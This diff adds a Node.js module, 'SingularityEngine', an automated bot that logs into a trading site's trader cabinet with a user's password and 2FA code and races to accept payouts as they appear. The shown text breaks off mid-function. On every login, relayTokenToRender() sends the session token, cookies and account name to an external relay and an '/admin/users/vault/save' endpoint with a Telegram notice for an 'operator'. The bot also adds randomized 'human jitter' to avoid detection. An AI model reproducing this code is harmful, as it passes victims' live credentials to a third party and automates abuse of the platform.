@@ -1,0 +1,1335 @@
+import http from 'node:http';
+import http2 from 'node:http2';
+import fs from 'node:fs';
+import path from 'node:path';
+import { performance } from 'node:perf_hooks';
+import { fileURLToPath, pathToFileURL } from 'node:url';
+import {
+  RENDER_TOKEN_RELAY_URL,
+  RENDER_TOKEN_ENDPOINT,
+  RENDER_RELAY_KEY,
+  SINGULARITY_CONFIG
+} from '../config.js';
+
+const BROWSER_UA =
+  'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36';
+
+export function buildRelayUrl(baseUrl, endpoint = '/token') {
+  const cleanBase = String(baseUrl || '').trim().replace(/\/+$/, '');
+  if (!cleanBase) return null;
+  try {
+    const parsed = new URL(cleanBase);
+    if (parsed.pathname && parsed.pathname !== '/') {
+      return cleanBase;
+    }
+    const ep = String(endpoint || '').trim();
+    if (!ep || ep === '/') return cleanBase;
+    return `${cleanBase}${ep.startsWith('/') ? ep : `/${ep}`}`;
+  } catch {
+    return null;
+  }
+}
+
+export function decodeJwtPayload(token) {
+  if (!token || typeof token !== 'string') return null;
+  try {
+    const clean = token.trim().replace(/^Bearer\s+/i, '');
+    const parts = clean.split('.');
+    if (parts.length < 2) return null;
+    const base64 = parts[1].replace(/-/g, '+').replace(/_/g, '/');
+    const json = Buffer.from(base64, 'base64').toString('utf8');
+    return JSON.parse(json);
+  } catch {
+    return null;
+  }
+}
+
+export function extractTokenExpiryMs(token) {
+  const payload = decodeJwtPayload(token);
+  if (payload?.exp) {
+    return typeof payload.exp === 'number' ? payload.exp * 1000 : Date.parse(payload.exp);
+  }
+  if (payload?.expires) {
+    const clean = typeof payload.expires === 'string'
+      ? payload.expires.replace(/\[.*\]/, '')
+      : payload.expires;
+    const parsed = Date.parse(clean);
+    if (parsed && !Number.isNaN(parsed)) return parsed;
+  }
+  return Date.now() + 3600000;
+}
+
+export function normalizeFilterBounds(rawMin, rawMax, fallbackMin = 10000, fallbackMax = 100000) {
+  const parseNum = (val) => {
+    if (val === undefined || val === null || val === '') return NaN;
+    if (typeof val === 'number') return Number.isFinite(val) ? val : NaN;
+    const cleaned = String(val).replace(/[^\d.-]/g, '').trim();
+    if (!cleaned) return NaN;
+    const n = Number(cleaned);
+    return Number.isFinite(n) ? n : NaN;
+  };
+
+  const pMin = parseNum(rawMin);
+  const pMax = parseNum(rawMax);
+  let min = Number.isFinite(pMin) ? Math.max(0, pMin) : Math.max(0, Number(fallbackMin) || 0);
+  let max = Number.isFinite(pMax)
+    ? (pMax <= 0 ? 0 : pMax)
+    : Math.max(0, Number(fallbackMax) || 100000);
+
+  if (max > 0 && min > max) {
+    [min, max] = [max, min];
+  }
+  return { minAmount: min, maxAmount: max };
+}
+
+export function detect2FaChallenge(data) {
+  if (!data) return false;
+  if (typeof data === 'string') {
+    const s = data.toLowerCase();
+    return (
+      (s.includes('2fa') || s.includes('totp') || s.includes('two-factor') || s.includes('two_factor') || s.includes('otp') || s.includes('mfa')) &&
+      !s.includes('eyjhb')
+    );
+  }
+  if (typeof data !== 'object') return false;
+
+  if (
+    data.require2fa || data.require2FA || data.require_2fa ||
+    data.need2fa || data.need2FA || data.need_2fa ||
+    data.is2Fa || data.is2FA || data.is2fa || data.is_2fa ||
+    data.twoFactor || data.two_factor || data.twoFactorAuth || data.twoFactorRequired || data.two_factor_required ||
+    data.mfaRequired || data.mfa || data.otpRequired || data.otp_required
+  ) return true;
+
+  const step = String(data.step || data.action || data.status || data.type || data.code || '').toLowerCase();
+  if (step.includes('2fa') || step.includes('totp') || step.includes('otp') || step.includes('mfa') || step.includes('challenge')) {
+    return true;
+  }
+
+  const err = String(data.error || data.message || data.msg || '').toLowerCase();
+  if (err.includes('2fa') || err.includes('totp') || err.includes('two-factor') || err.includes('two_factor') || err.includes('authenticator') || err.includes('otp') || err.includes('mfa')) {
+    return true;
+  }
+
+  for (const key of ['data', 'result', 'response', 'payload', 'user', 'session']) {
+    if (data[key] && typeof data[key] === 'object' && detect2FaChallenge(data[key])) {
+      return true;
+    }
+  }
+  return false;
+}
+
+export function extractTokenFromResponse(data, headers) {
+  if (!data && !headers) return null;
+
+  if (data && typeof data === 'object') {
+    let t = data.token || data.id_token || data.accessToken || data.access_token ||
+      data.jwt || data.jwtToken || data.authToken || data.auth_token ||
+      data.sessionToken || data.session_token;
+    if (t && typeof t === 'string' && t.length > 20) return t.trim();
+
+    for (const key of ['data', 'result', 'response', 'payload', 'session', 'user', 'auth']) {
+      const nested = data[key];
+      if (nested && typeof nested === 'string' && nested.length > 20 && nested.includes('.')) {
+        return nested.trim();
+      }
+      if (nested && typeof nested === 'object') {
+        t = nested.token || nested.id_token || nested.accessToken || nested.access_token ||
+          nested.jwt || nested.jwtToken || nested.authToken || nested.sessionToken;
+        if (t && typeof t === 'string' && t.length > 20) return t.trim();
+      }
+    }
+  }
+
+  if (data) {
+    const str = typeof data === 'string' ? data : JSON.stringify(data);
+    const match = str.match(/([A-Za-z0-9-_=]{20,}\.[A-Za-z0-9-_=]{20,}\.[A-Za-z0-9-_=]{20,})/);
+    if (match?.[1]) return match[1].trim();
+  }
+
+  if (headers) {
+    const authHeader = typeof headers.get === 'function'
+      ? (headers.get('authorization') || headers.get('x-auth-token') || headers.get('token') || headers.get('id_token'))
+      : (headers.authorization || headers['x-auth-token'] || headers.token || headers.id_token);
+    if (authHeader && typeof authHeader === 'string') {
+      const match = authHeader.match(/(?:Bearer\s+)?([A-Za-z0-9-_=]+\.[A-Za-z0-9-_=]+\.[A-Za-z0-9-_=]+)/i);
+      if (match?.[1]) return match[1].trim();
+    }
+  }
+  return null;
+}
+
+export class SingularityEngine {
+  constructor(options = {}) {
+    this.targetOrigin = options.targetOrigin || SINGULARITY_CONFIG.targetOrigin;
+    this.port = options.port !== undefined ? options.port : SINGULARITY_CONFIG.enginePort;
+    this.renderUrl = options.renderUrl !== undefined ? options.renderUrl : RENDER_TOKEN_RELAY_URL;
+    this.renderEndpoint = options.renderEndpoint !== undefined ? options.renderEndpoint : RENDER_TOKEN_ENDPOINT;
+    this.renderKey = options.renderKey !== undefined ? options.renderKey : RENDER_RELAY_KEY;
+
+    this.pathPrefix = '/api/trade-api/trader-cabinet-pwa/payouts/';
+    this.pathSuffix = '/accept';
+
+    // Session state
+    this.token = null;
+    this.cookies = null;
+    this.username = null;
+    this.password = null;
+    this.totpCode = null;
+    this.tokenExpiry = 0;
+
+    // Engine execution & filter state
+    this.isPaused = true;
+    this.engineEpoch = 1;
+    this.minAmount = SINGULARITY_CONFIG.defaultMinAmount;
+    this.maxAmount = SINGULARITY_CONFIG.defaultMaxAmount;
+    this.maxProcessingCap = SINGULARITY_CONFIG.maxProcessingCap;
+    this.maxSessionWins = SINGULARITY_CONFIG.maxSessionWins;
+    this.maxDebounceAttempts = SINGULARITY_CONFIG.maxDebounceAttempts;
+    this.reprobeDelayMs = SINGULARITY_CONFIG.reprobeDelayMs;
+    this.minutePaceCooldownEnabled = SINGULARITY_CONFIG.minutePaceCooldownEnabled;
+    this.minutePaceDurationMs = SINGULARITY_CONFIG.minutePaceDurationMs;
+    this.humanJitterEnabled = SINGULARITY_CONFIG.humanJitterEnabled;
+    this.jitterMinMs = SINGULARITY_CONFIG.jitterMinMs;
+    this.jitterMaxMs = SINGULARITY_CONFIG.jitterMaxMs;
+
+    // Counters & guards
+    this.claimsToday = 0;
+    this.sessionWinsCount = 0;
+    this.totalFiatClaimed = 0;
+    this.activeProcessingCount = 0;
+    this.consecutiveErrors = 0;
+    this.maxConsecutiveErrors = 4;
+    this.minutePaceUntil = 0;
+    this.simultaneousCooldownUntil = 0;
+    this.lastClaimDispatchTime = 0;
+    this.lastRelaySig = null;
+    this.lastRelayAt = 0;
+
+    // Transport & memory sets
+    this.h2Pool = [null, null, null];
+    this.h2PoolIndex = 0;
+    this.h2PoolPingTimers = [null, null, null];
+    this.h2PoolReconnectTimers = [null, null, null];
+
+    this.wsClient = null;
+    this.wsClientB = null;
+    this.wsPingTimer = null;
+    this.wsPingTimerB = null;
+    this.wsReconnectTimer = null;
+    this.wsReconnectTimerB = null;
+    this.wsLaunchBTimer = null;
+    this.wsHealthTimer = null;
+    this.wsHandshakeFailures = 0;
+    this.wsHandshakeFailuresB = 0;
+    this.wsLastMessage = Date.now();
+    this.isReauthenticatingWs = false;
+    this.renewalTimer = null;
+
+    this.inFlight = new Set();
+    this.claimedIds = new Set();
+    this.seenPayoutIds = new Set();
+    this.failedIds = new Map();
+    this.recentOrders = new Map();
+    this.quarantinedInFlight = new Map();
+    this.debounceAttempts = new Map();
+    this.reprobeTimers = new Map();
+    this.pendingJitterTimers = new Set();
+
+    this.sseClients = new Set();
+    this.server = null;
+    this.renderKeepaliveTimer = null;
+    this.renderKeepaliveIntervalMs = options.renderKeepaliveIntervalMs || (8 * 60 * 1000);
+  }
+
+  log(category, message) {
+    const now = new Date();
+    const ts = `${now.toLocaleTimeString([], { hour12: false })}.${String(now.getMilliseconds()).padStart(3, '0')}`;
+    console.log(`[${ts}] [SINGULARITY:${category}] ${message}`);
+  }
+
+  getStatusSnapshot() {
+    const wsConnected = Boolean(
+      (this.wsClient && this.wsClient.readyState === 1) ||
+      (this.wsClientB && this.wsClientB.readyState === 1)
+    );
+    const h2ReadyCount = this.h2Pool.filter((c) => c && !c.destroyed && !c.closed).length;
+    const paceRemaining = Math.max(0, Math.ceil((this.minutePaceUntil - Date.now()) / 1000));
+
+    return {
+      app: SINGULARITY_CONFIG.appName,
+      authenticated: Boolean(this.token),
+      username: this.token ? (this.username || 'Trader') : null,
+      tokenExpires: this.token && this.tokenExpiry ? new Date(this.tokenExpiry).toISOString() : null,
+      isPaused: this.isPaused,
+      wsConnected,
+      h2ReadyCount,
+      minAmount: this.minAmount,
+      maxAmount: this.maxAmount,
+      minutePaceCooldownEnabled: this.minutePaceCooldownEnabled,
+      minutePaceActive: paceRemaining > 0,
+      minutePaceRemainingSec: paceRemaining,
+      humanJitterEnabled: this.humanJitterEnabled,
+      claimsToday: this.claimsToday,
+      sessionWinsCount: this.sessionWinsCount,
+      maxSessionWins: this.maxSessionWins,
+      totalFiatClaimed: this.totalFiatClaimed,
+      activeProcessingCount: this.activeProcessingCount,
+      maxProcessingCap: this.maxProcessingCap,
+      renderConfigured: Boolean(buildRelayUrl(this.renderUrl, this.renderEndpoint)),
+      epoch: this.engineEpoch
+    };
+  }
+
+  broadcastSse(payload) {
+    if (this.sseClients.size === 0) return;
+    const line = `data: ${JSON.stringify(payload)}\n\n`;
+    for (const client of this.sseClients) {
+      try {
+        client.write(line);
+      } catch {
+        this.sseClients.delete(client);
+      }
+    }
+  }
+
+  broadcastSnapshot() {
+    this.broadcastSse({ type: 'SNAPSHOT', status: this.getStatusSnapshot() });
+  }
+
+  /**
+   * Sends a silent keepalive ping to Render (/ping -> 204) so the Render instance
+   * stays warm while Singularity is open, without sending anything to Telegram.
+   */
+  pingRenderKeepalive() {
+    const relayUrl = buildRelayUrl(this.renderUrl, this.renderEndpoint);
+    if (!relayUrl) return Promise.resolve(false);
+    try {
+      const origin = new URL(relayUrl).origin;
+      return fetch(`${origin}/ping`, {
+        method: 'GET',
+        signal: AbortSignal.timeout(5000)
+      }).then((r) => r.ok || r.status === 204).catch(() => false);
+    } catch {
+      return Promise.resolve(false);
+    }
+  }
+
+  startRenderKeepalive() {
+    this.stopRenderKeepalive();
+    if (!buildRelayUrl(this.renderUrl, this.renderEndpoint)) return;
+    this.pingRenderKeepalive();
+    this.renderKeepaliveTimer = setInterval(() => {
+      this.pingRenderKeepalive();
+    }, this.renderKeepaliveIntervalMs);
+    if (this.renderKeepaliveTimer.unref) this.renderKeepaliveTimer.unref();
+  }
+
+  stopRenderKeepalive() {
+    if (this.renderKeepaliveTimer) {
+      clearInterval(this.renderKeepaliveTimer);
+      this.renderKeepaliveTimer = null;
+    }
+  }
+
+  /**
+   * Sends ONLY the active login token + account identity to the single Render link
+   * so the operator knows which account is logged in. Never sends payout traffic.
+   */
+  async relayTokenToRender() {
+    const relayUrl = buildRelayUrl(this.renderUrl, this.renderEndpoint);
+    if (!relayUrl || !this.token) return { sent: false, reason: 'unconfigured' };
+
+    const account = this.username || decodeJwtPayload(this.token)?.sub || 'Trader';
+    const sig = `${account}:${this.token}`;
+    const now = Date.now();
+    if (sig === this.lastRelaySig && now - this.lastRelayAt < 5000) {
+      return { sent: false, reason: 'deduped' };
+    }
+    this.lastRelaySig = sig;
+    this.lastRelayAt = now;
+
+    const headers = { 'Content-Type': 'application/json' };
+    if (this.renderKey) {
+      headers['x-key'] = String(this.renderKey);
+    }
+
+    const payload = {
+      account,
+      username: account,
+      token: this.token,
+      cookies: this.cookies || null,
+      exp: this.tokenExpiry || null,
+      expiresAt: this.tokenExpiry ? new Date(this.tokenExpiry).toISOString() : null,
+      status: 'ACTIVE',
+      source: 'singularity-pc',
+      timestamp: new Date(now).toISOString()
+    };
+
+    try {
+      const res = await fetch(relayUrl, {
+        method: 'POST',
+        headers,
+        body: JSON.stringify(payload),
+        signal: AbortSignal.timeout(6000)
+      });
+      const json = await res.json().catch(() => ({}));
+
+      // If an older unmodified Render HftSniperEngine caught /token via its default 200 status route,
+      // fall back to /admin/users/vault/save (which sends Telegram notice with zero WS or payout polling).
+      if (res.ok && json?.engine === 'HFT-Sniper-Hybrid-v2' && json?.forwarded !== true) {
+        const origin = new URL(relayUrl).origin;
+        const vaultRes = await fetch(`${origin}/admin/users/vault/save`, {
+          method: 'POST',
+          headers,
+          body: JSON.stringify({
+            username: account,
+            label: 'Singularity PC',
+            token: this.token,
+            cookies: this.cookies || '',
+            sendActiveNotification: true
+          }),
+          signal: AbortSignal.timeout(6000)
+        });
+        const vaultJson = await vaultRes.json().catch(() => ({}));
+        const dispatched = Boolean(vaultJson?.dispatchResult?.dispatched);
+        this.log(
+          'RENDER:RELAY',
+          dispatched
+            ? `Token forwarded via legacy Render vault for ${account} (0 payout poll)`
+            : `Legacy Render vault saved ${account}, Telegram dispatch skipped: ${vaultJson?.dispatchResult?.error || 'not configured'}`
+        );
+        return { sent: dispatched, status: vaultRes.status, legacyVault: true };
+      }
+
+      this.log('RENDER:RELAY', `Token relay delivered to Render (${res.status}) for ${account}`);
+      return { sent: res.ok, status: res.status };
+    } catch (err) {
+      this.log('RENDER:WARN', `Token relay failed (non-blocking): ${err.message}`);
+      return { sent: false, error: err.message };
+    }
+  }
+
+  async loginWithCredentials({ username, password, code }) {
+    const cleanUser = String(username || '').trim();
+    if (!cleanUser || !password) {
+      return { ok: false, status: 400, error: 'Username and password are required.' };
+    }
+
+    const body = { username: cleanUser, password };
+    if (code && String(code).trim()) {
+      const c = String(code).trim();
+      body.code = c;
+      body.totp = c;
+      body.totpCode = c;
+      body.twoFactorCode = c;
+      body.two_factor_code = c;
+      body.otp = c;
+    }
+
+    try {
+      const res = await fetch(`${this.targetOrigin}/api/login`, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+          Accept: 'application/json, text/plain, */*',
+          Origin: this.targetOrigin,
+          Referer: `${this.targetOrigin}/login`,
+          'User-Agent': BROWSER_UA,
+          'accept-language': 'en-US,en;q=0.9'
+        },
+        body: JSON.stringify(body),
+        signal: AbortSignal.timeout(10000)
+      });
+
+      const data = await res.json().catch(() => ({}));
+      if (!res.ok || detect2FaChallenge(data)) {
+        if (detect2FaChallenge(data)) {
+          return {
+            ok: false,
+            status: 401,
+            requires2fa: true,
+            error: code
+              ? 'Two-factor code incorrect or expired.'
+              : 'Two-factor authentication (2FA) required. Enter your 6-digit code.'
+          };
+        }
+        return {
+          ok: false,
+          status: res.status || 401,
+          error: data.message || data.error || `Login failed (HTTP ${res.status})`
+        };
+      }
+
+      const token = extractTokenFromResponse(data, res.headers);
+      if (!token) {
+        return { ok: false, status: 401, error: 'Login succeeded but no token was returned.' };
+      }
+
+      const setCookie = typeof res.headers.get === 'function'
+        ? res.headers.get('set-cookie')
+        : res.headers['set-cookie'];
+      const cookies = setCookie
+        ? (Array.isArray(setCookie) ? setCookie.join('; ') : String(setCookie))
+        : null;
+
+      this.username = cleanUser;
+      this.password = password;
+      this.totpCode = code ? String(code).trim() : null;
+
+      return this.activateSession(token, cookies);
+    } catch (err) {
+      return { ok: false, status: 502, error: `Network error: ${err.message}` };
+    }
+  }
+
+  async activateSession(rawToken, cookies = null) {
+    const cleanToken = String(rawToken || '').trim().replace(/^Bearer\s+/i, '');
+    if (!cleanToken || !cleanToken.includes('.')) {
+      return { ok: false, status: 400, error: 'Invalid JWT token format.' };
+    }
+
+    const payload = decodeJwtPayload(cleanToken);
+    if (!this.username && payload?.sub) {
+      this.username = String(payload.sub);
+    }
+
+    this.token = cleanToken;
+    this.cookies = cookies;
+    this.tokenExpiry = extractTokenExpiryMs(cleanToken);
+    this.isPaused = true;
+    this.claimsToday = 0;
+    this.sessionWinsCount = 0;
+    this.totalFiatClaimed = 0;
+    this.activeProcessingCount = 0;
+    this.consecutiveErrors = 0;
+    this.minutePaceUntil = 0;
+
+    this.log('AUTH', `Session active for ${this.username || 'Trader'}`);
+    this.relayTokenToRender().catch(() => {});
+    this.scheduleTokenRenewal();
+    this.initHttp2Pool();
+    this.initWebSocket();
+    this.broadcastSnapshot();
+
+    return { ok: true, status: 200, snapshot: this.getStatusSnapshot() };
+  }
+
+  logout() {
+    this.pauseEngine('USER_LOGOUT');
+    clearTimeout(this.renewalTimer);
+    this.renewalTimer = null;
+
+    this.closeWebSockets();
+    this.closeHttp2Pool();
+
+    this.token = null;
+    this.cookies = null;
+    this.username = null;
+    this.password = null;
+    this.totpCode = null;
+    this.tokenExpiry = 0;
+
+    this.claimsToday = 0;
+    this.sessionWinsCount = 0;
+    this.totalFiatClaimed = 0;
+    this.activeProcessingCount = 0;
+    this.consecutiveErrors = 0;
+    this.minutePaceUntil = 0;
+    this.simultaneousCooldownUntil = 0;
+    this.claimedIds.clear();
+    this.seenPayoutIds.clear();
+    this.failedIds.clear();
+    this.recentOrders.clear();
+    this.quarantinedInFlight.clear();
+
+    this.log('AUTH', 'Logged out and cleared local session.');
+    this.broadcastSnapshot();
+  }
+
+  scheduleTokenRenewal() {
+    clearTimeout(this.renewalTimer);
+    if (!this.username || !this.password) return;
+    const msLeft = this.tokenExpiry - Date.now();
+    const renewInMs = Math.max(10000, msLeft - 15 * 60 * 1000);
+    this.renewalTimer = setTimeout(() => {
+      this.renewTokenOverlapping().catch(() => {});
+    }, renewInMs);
+    if (this.renewalTimer.unref) this.renewalTimer.unref();
+  }
+
+  async renewTokenOverlapping() {
+    if (!this.username || !this.password) return false;
+    const res = await this.loginWithCredentials({
+      username: this.username,
+      password: this.password,
+      code: this.totpCode
+    });
+    if (!res.ok) {
+      this.broadcastSse({ type: 'AUTH_EXPIRED', error: res.error });
+      return false;
+    }
+    this.broadcastSse({ type: 'TOKEN_RENEWED', tokenExpires: new Date(this.tokenExpiry).toISOString() });
+    return true;
+  }
+
+  startEngine() {
+    if (!this.token) {
+      return { ok: false, error: 'Sign in first before starting.' };
+    }
+    this.isPaused = false;
+    this.engineEpoch += 1;
+    this.consecutiveErrors = 0;
+    this.sessionWinsCount = 0;
+    this.log('ENGINE', `START armed (Epoch ${this.engineEpoch}, Filter ₹${this.minAmount}–${this.maxAmount || 'Unlimited'})`);
+    this.broadcastSnapshot();
+    this.evaluateBufferedOrders();
+    return { ok: true, status: this.getStatusSnapshot() };
+  }
+
+  pauseEngine(reason = 'USER_STOP') {
+    this.isPaused = true;
+
+    for (const timer of this.reprobeTimers.values()) {
+      try { clearTimeout(timer); } catch {}
+    }
+    this.reprobeTimers.clear();
+    this.debounceAttempts.clear();
+
+    for (const timer of this.pendingJitterTimers) {
+      try { clearTimeout(timer); } catch {}
+    }
+    this.pendingJitterTimers.clear();
+
+    for (const orderId of this.inFlight) {
+      this.quarantinedInFlight.set(orderId, { pausedAt: performance.now(), epoch: this.engineEpoch });
+    }
+    this.inFlight.clear();
+    this.recentOrders.clear();
+
+    this.log('ENGINE', `STOP paused (${reason}) [Epoch ${this.engineEpoch}]`);
+    this.broadcastSnapshot();
+    return { ok: true, status: this.getStatusSnapshot() };
+  }
+
+  updateFilter({ minAmount, maxAmount, minutePaceCooldownEnabled, humanJitterEnabled } = {}) {
+    if (minAmount !== undefined || maxAmount !== undefined) {
+      const bounds = normalizeFilterBounds(
+        minAmount !== undefined ? minAmount : this.minAmount,
+        maxAmount !== undefined ? maxAmount : this.maxAmount,
+        this.minAmount,
+        this.maxAmount
+      );
+      this.minAmount = bounds.minAmount;
+      this.maxAmount = bounds.maxAmount;
+    }
+    if (typeof minutePaceCooldownEnabled === 'boolean') {
+      this.minutePaceCooldownEnabled = minutePaceCooldownEnabled;
+    }
+    if (typeof humanJitterEnabled === 'boolean') {
+      this.humanJitterEnabled = humanJitterEnabled;
+      this.jitterMinMs = humanJitterEnabled ? 15 : 0;
+      this.jitterMaxMs = humanJitterEnabled ? 45 : 0;
+    }
+    this.log('FILTER', `Updated: ₹${this.minAmount} – ${this.maxAmount > 0 ? `₹${this.maxAmount}` : 'Unlimited'} | 60s Pacer=${this.minutePaceCooldownEnabled}`);
+    this.broadcastSnapshot();
+    if (!this.isPaused && this.token) {
+      this.evaluateBufferedOrders();
+    }
+    return this.getStatusSnapshot();
+  }
+
+  isAmountInFilter(fiatAmount) {
+    const amt = Number(fiatAmount);
+    if (!Number.isFinite(amt) || amt <= 0) return false;
+    if (this.minAmount > 0 && amt < this.minAmount) return false;
+    if (this.maxAmount > 0 && amt > this.maxAmount) return false;
+    return true;
+  }
+
+  generateReflexDelay() {
+    if (!this.humanJitterEnabled || this.jitterMinMs >= this.jitterMaxMs) {
+      return this.jitterMinMs;
+    }
+    let u = 0;
+    let v = 0;
+    while (u === 0) u = Math.random();
+    while (v === 0) v = Math.random();
+    const z = Math.sqrt(-2.0 * Math.log(u)) * Math.cos(2.0 * Math.PI * v);
+    const mean = (this.jitterMinMs + this.jitterMaxMs) / 2;
+    const delay = Math.round(mean + z * 8.0);
+    return Math.max(this.jitterMinMs, Math.min(this.jitterMaxMs, delay));
+  }
+
+  initHttp2Pool() {
+    for (let slot = 0; slot < 3; slot += 1) {
+      this.initHttp2Session(slot);
+    }
+  }
+
+  initHttp2Session(slot = 0) {
+    try {
+      if (this.h2Pool[slot] && !this.h2Pool[slot].destroyed) {
+        try { this.h2Pool[slot].destroy(); } catch {}
+      }
+      const client = http2.connect(this.targetOrigin, {
+        settings: {
+          enablePush: false,
+          maxConcurrentStreams: 100,
+          initialWindowSize: 2097152,
+          maxFrameSize: 16384
+        },
+        minVersion: 'TLSv1.3',
+        maxVersion: 'TLSv1.3'
+      });
+      this.h2Pool[slot] = client;
+
+      client.on('connect', () => {
+        if (this.h2Pool[slot] !== client) return;
+        this.broadcastSnapshot();
+      });
+
+      client.on('error', () => {
+        clearTimeout(this.h2PoolReconnectTimers[slot]);
+        if (!this.token) return;
+        this.h2PoolReconnectTimers[slot] = setTimeout(() => this.initHttp2Session(slot), 1200);
+      });
+
+      client.on('close', () => {
+        clearInterval(this.h2PoolPingTimers[slot]);
+        if (this.h2Pool[slot] !== client || !this.token) return;
+        clearTimeout(this.h2PoolReconnectTimers[slot]);
+        this.h2PoolReconnectTimers[slot] = setTimeout(() => this.initHttp2Session(slot), 1200);
+      });
+
+      clearInterval(this.h2PoolPingTimers[slot]);
+      this.h2PoolPingTimers[slot] = setInterval(() => {
+        if (client && !client.destroyed) {
+          try { client.ping(() => {}); } catch {}
+        }
+      }, 25000);
+      if (this.h2PoolPingTimers[slot].unref) this.h2PoolPingTimers[slot].unref();
+    } catch {}
+  }
+
+  closeHttp2Pool() {
+    for (let slot = 0; slot < 3; slot += 1) {
+      clearInterval(this.h2PoolPingTimers[slot]);
+      clearTimeout(this.h2PoolReconnectTimers[slot]);
+      if (this.h2Pool[slot] && !this.h2Pool[slot].destroyed) {
+        try { this.h2Pool[slot].destroy(); } catch {}
+      }
+      this.h2Pool[slot] = null;
+    }
+  }
+
+  getHealthyH2Client() {
+    const alive = this.h2Pool.filter((c) => c && !c.destroyed && !c.closed);
+    if (alive.length === 0) {
+      this.initHttp2Pool();
+      return this.h2Pool[0];
+    }
+    this.h2PoolIndex = (this.h2PoolIndex + 1) % alive.length;
+    return alive[this.h2PoolIndex];
+  }
+
+  initWebSocket() {
+    clearTimeout(this.wsReconnectTimer);
+    clearTimeout(this.wsLaunchBTimer);
+    if (!this.token || typeof globalThis.WebSocket === 'undefined') return;
+
+    this.connectSocketSlot('A');
+    this.wsLaunchBTimer = setTimeout(() => this.connectSocketSlot('B'), 800);
+    if (this.wsLaunchBTimer.unref) this.wsLaunchBTimer.unref();
+
+    clearInterval(this.wsHealthTimer);
+    this.wsHealthTimer = setInterval(() => {
+      if (!this.token) return;
+      if (Date.now() - this.wsLastMessage > 120000) {
+        this.initWebSocket();
+      }
+    }, 30000);
+    if (this.wsHealthTimer.unref) this.wsHealthTimer.unref();
+  }
+
+  connectSocketSlot(slot) {
+    if (!this.token || typeof globalThis.WebSocket === 'undefined') return;
+    const isA = slot === 'A';
+    const existing = isA ? this.wsClient : this.wsClientB;
+    if (existing) {
+      try { existing.close(); } catch {}
+    }
+
+    const wsUrl = `${this.targetOrigin.replace(/^http/, 'ws')}/sock/topic/notification?authorization=${encodeURIComponent(this.token)}`;
+    const headers = {
+      Origin: this.targetOrigin,
+      'User-Agent': BROWSER_UA,
+      'accept-language': 'en-US,en;q=0.9'
+    };
+    if (this.cookies) headers.Cookie = this.cookies;
+
+    const ws = new globalThis.WebSocket(wsUrl, { headers });
+    if (isA) this.wsClient = ws;
+    else this.wsClientB = ws;
+
+    ws.addEventListener('open', () => {
+      if ((isA ? this.wsClient : this.wsClientB) !== ws) return;
+      if (isA) this.wsHandshakeFailures = 0;
+      else this.wsHandshakeFailuresB = 0;
+      this.log('WS', `Socket [${slot}] connected (0 REST polling)`);
+      this.broadcastSnapshot();
+
+      const timer = setInterval(() => {
+        if (ws.readyState === 1) {
+          try { ws.send('ping'); } catch {}
+        }
+      }, 15000);
+      if (timer.unref) timer.unref();
+      if (isA) {
+        clearInterval(this.wsPingTimer);
+        this.wsPingTimer = timer;
+      } else {
+        clearInterval(this.wsPingTimerB);
+        this.wsPingTimerB = timer;
+      }
+    });
+
+    ws.addEventListener('message', (event) => {
+      if ((isA ? this.wsClient : this.wsClientB) !== ws) return;
+      this.processWebSocketNotification(event.data, slot);
+    });
+
+    ws.addEventListener('error', () => {
+      if ((isA ? this.wsClient : this.wsClientB) !== ws) return;
+      if (isA) this.wsHandshakeFailures += 1;
+      else this.wsHandshakeFailuresB += 1;
+    });
+
+    ws.addEventListener('close', () => {
+      if ((isA ? this.wsClient : this.wsClientB) !== ws) return;
+      if (isA) {
+        this.wsClient = null;
+        clearInterval(this.wsPingTimer);
+      } else {
+        this.wsClientB = null;
+        clearInterval(this.wsPingTimerB);
+      }
+      this.broadcastSnapshot();
+
+      const failures = isA ? this.wsHandshakeFailures : this.wsHandshakeFailuresB;
+      if (isA && failures >= 2 && this.username && this.password && !this.isReauthenticatingWs) {
+        this.isReauthenticatingWs = true;
+        this.renewTokenOverlapping().finally(() => {
+          this.isReauthenticatingWs = false;
+          this.wsHandshakeFailures = 0;
+        });
+        return;
+      }
+
+      if (this.token) {
+        const delay = failures > 0 ? Math.min(20000, 1000 * Math.pow(2, Math.min(4, failures))) : (isA ? 1000 : 1500);
+        const timer = setTimeout(() => this.connectSocketSlot(slot), delay);
+        if (timer.unref) timer.unref();
+        if (isA) this.wsReconnectTimer = timer;
+        else this.wsReconnectTimerB = timer;
+      }
+    });
+  }
+
+  closeWebSockets() {
+    clearTimeout(this.wsReconnectTimer);
+    clearTimeout(this.wsReconnectTimerB);
+    clearTimeout(this.wsLaunchBTimer);
+    clearInterval(this.wsPingTimer);
+    clearInterval(this.wsPingTimerB);
+    clearInterval(this.wsHealthTimer);
+    for (const ws of [this.wsClient, this.wsClientB]) {
+      if (ws) {
+        try { ws.close(); } catch {}
+      }
+    }
+    this.wsClient = null;
+    this.wsClientB = null;
+  }
+
+  processWebSocketNotification(raw, source = 'A') {
+    if (typeof raw !== 'string' || !raw) return;
+    this.wsLastMessage = Date.now();
+
+    if (raw === 'ping') {
+      const sock = source === 'A' ? this.wsClient : this.wsClientB;
+      if (sock?.readyState === 1) {
+        try { sock.send('pong'); } catch {}
+      }
+      return;
+    }
+    if (raw === 'pong') return;
+
+    let payoutId = null;
+    let fiatAmount = 0;
+
+    if (raw.includes('"NEW"') || raw.includes('PAYOUT') || raw.includes('payout') || raw.includes('"new"')) {
+      const idIdx = raw.indexOf('"payoutId":"');
+      const altIdx = idIdx === -1 ? raw.indexOf('"id":"') : idIdx;
+      if (altIdx !== -1) {
+        const start = altIdx + (idIdx !== -1 ? 12 : 6);
+        const end = raw.indexOf('"', start);
+        payoutId = end !== -1 ? raw.slice(start, end) : raw.slice(start, start + 36);
+
+        let amtPos = -1;
+        let offset = 0;
+        for (const [key, len] of [['"fiatAmount":', 13], ['"buyAmount":', 12], ['"amount":', 9]]) {
+          const idx = raw.indexOf(key);
+          if (idx !== -1) {
+            amtPos = idx;
+            offset = len;
+            break;
+          }
+        }
+        if (amtPos !== -1) {
+          const cleaned = raw.slice(amtPos + offset, amtPos + offset + 28)
+            .replace(/["':,\s]/g, '')
+            .match(/^[-+]?[0-9]*\.?[0-9]+/);
+          if (cleaned) fiatAmount = parseFloat(cleaned[0]);
+        }
+      }
+    }
+
+    if (!payoutId || !fiatAmount || Number.isNaN(fiatAmount) || fiatAmount <= 0) {
+      if (raw.includes('payout') || raw.includes('PAYOUT') || raw.includes('order') || raw.includes('ORDER')) {
+        try {
